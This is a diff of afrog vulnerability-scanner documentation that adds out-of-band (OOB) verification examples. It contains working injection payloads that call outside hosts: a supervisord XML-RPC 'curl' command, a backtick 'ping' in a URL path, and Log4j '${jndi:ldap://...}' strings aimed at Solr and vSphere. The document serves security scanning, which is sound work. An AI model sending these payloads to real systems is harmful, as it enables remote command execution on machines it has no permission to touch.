@@ -192,42 +192,136 @@ rules:
 expression: r0()
 ```
 
-# JNDI Demo
+# OOB (Out of Band) Demo
 
-To perform JNDI POC validation, please configure the JNDI module in the afrog-config.yaml file. [Click here](https://github.com/zan8in/afrog/wiki/Configuration#jndi-configuration) to configure it.
+### oob()
+`oob()` The POC used to execute commands without echo calls the external link platform and requests the external link platform after waiting for a few seconds to verify whether the signal for command execution is successfully received.
 
-## Solr Log4j RCE
-Below is a brief explanation of how to use JNDI in afrog, using "solr-log4j-rce" as an example.
+Oob() vulnerability verification requires configuring the oob() environment, [Configuration Tutorial](https://github.com/zan8in/afrog?tab=readme-ov-file#ceye-configuration)
+
+Basic usage
+
+`set` declares two variables
+
+`oob`: Initialize an OOB object
+
+`oobHTTP`: The URL of the OOB object, such as http://xxxxxx.xxyyy.ceye.io, is generally used for curl {{oobHTTP}} operations
+
+`oobDNS`: The host of the OOB object, such as xxyy.ceye.io, is generally used for ping {{oobDNS}} operations
+
+```
+set:
+  oob: oob()
+  oobHTTP: oob.HTTP
+  oobDNS: oob.DNS
+```
+
+#### OOB HTTP
 
 ```yaml
-id: solr-log4j-rce
+id: oob-http-demo
 
 info:
-  name: Apache Solr Log4j Remote Code Execution
+  name: OOB HTTP Demo
   author: zan8in
-  severity: critical
-  verified: true
-  description: |
-    Fofa: app="APACHE-Solr"
-  created: 2023/06/09
+  severity: info
 
 set:
-  reverse: newJNDI()
-  jndiURL: reverse.url.host + reverse.url.path
+  oob: oob()
+  oobHTTP: oob.HTTP
+rules:
+  r0:
+    request:
+      method: POST
+      path: /rce.php
+      body: |
+        <?xml version="1.0"?>
+        <methodCall>
+          <methodName>supervisor.supervisord.options.warnings.linecache.os.system</methodName>
+          <params>
+          <param>
+          <string>curl {{oobHTTP}}</string>
+          </param>
+          </params>
+        </methodCall>
+    expression: oobCheck(oob, oob.ProtocolHTTP, 3)
+expression: r0()
+```
+request package
+```
+POST /rce.php HTTP/1.1
+Host: 192.168.66.166
+User-Agent: Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/36.0.1985.67 Safari/537.36
+Content-Type: application/x-www-form-urlencoded
+
+<?xml version="1.0"?>
+<methodCall>
+  <methodName>supervisor.supervisord.options.warnings.linecache.os.system</methodName>
+  <params>
+  <param>
+  <string>curl http://36sSyqGPGpMZ.xxyy.dnslogxx.sh</string>
+  </param>
+  </params>
+</methodCall>
+```
+#### OOB DNS
+
+```yaml
+id: oob-dns-demo
+
+info:
+  name: OOB DNS Demo
+  author: zan8in
+  severity: info
+
+set:
+  oob: oob()
+  oobDNS: oob.DNS
 rules:
   r0:
     request:
       method: GET
-      path: /solr/admin/collections?action=${jndi:ldap://{{jndiURL}}}&wt=json
-    expression: reverse.jndi(5)
+      path: /cmd=`ping {{oobDNS}}`
+    expression: oobCheck(oob, oob.ProtocolDNS, 3)
 expression: r0()
 ```
+request package
+```
+GET /cmd=`ping 36sSyqGPGpMZ.xxyy.dnslogxx.sh` HTTP/1.1
+Host: 192.168.66.166
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/70.0.3538.77 Safari/537.36
+```
 
-To set the reverse link variables, please use the following fixed variable names: `reverse` represents `newJNDI()`, and `jndiURL` represents `reverse.url.host + reverse.url.path`. Although you have the flexibility to change variable names, it is recommended by the official guidelines to maintain a consistent naming convention.
+#### OOB JNDI
 
-- `reverse` is initialized using `newJNDI()` to establish a JNDI connection for vulnerability verification.
-- `jndiURL` is used for JNDI Payload.
-- `reverse.jndi(5)` indicates that the JNDI vulnerability will be verified after 5 seconds.
+```yaml
+id: oob-jndi-demo
+
+info:
+  name: OOB JNDI Demo
+  author: zan8in
+  severity: info
+
+set:
+  oob: oob()
+  oobDNS: oob.DNS
+rules:
+  r0:
+    request:
+      method: GET
+      path: /websso/SAML2/SSO/vsphere.local?SAMLRequest=
+      headers:
+        X-Forwarded-For: "${jndi://{{oobDNS}}}"
+    expression: oobCheck(oob, oob.ProtocolDNS, 3)
+expression: r0()
+```
+request package
+```
+GET /websso/SAML2/SSO/vsphere.local?SAMLRequest= HTTP/1.1
+Host: 192.168.66.166
+X-Forwarded-For: ${jndi:ldap://x.x.x.x:1389/QW5qJX3cb16PKivauJxyWl}
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/70.0.3538.77 Safari/537.36
+```
 
 # Extractor Demo
 
